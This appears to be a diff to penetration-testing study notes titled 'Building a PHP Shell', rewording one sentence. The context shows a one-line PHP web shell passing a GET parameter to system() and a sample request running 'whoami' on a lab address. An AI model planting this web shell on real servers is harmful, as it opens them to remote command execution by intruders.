@@ -5,7 +5,7 @@
 ***
 ## Building a PHP Shell:
 _<_?php and ?_>_ are the opening/closing tags<br> 
-Using the system() function and $_GET[] we can build a php file that executes anything that is passed to the GET function.<br><br>
+Using the system() function and $_GET[] we can build a php file that executes anything that is passed to GET from the URL.<br><br>
 _For example..._<br>
 If we write _<_?php system($_GET['cmd'])?> and we type http://10.0.17.105/php.info?cmd=whoami in a browser(10.0.17.105 being the address of the computer that has the php file on it):<br>
 The browser will write "apache":<br>
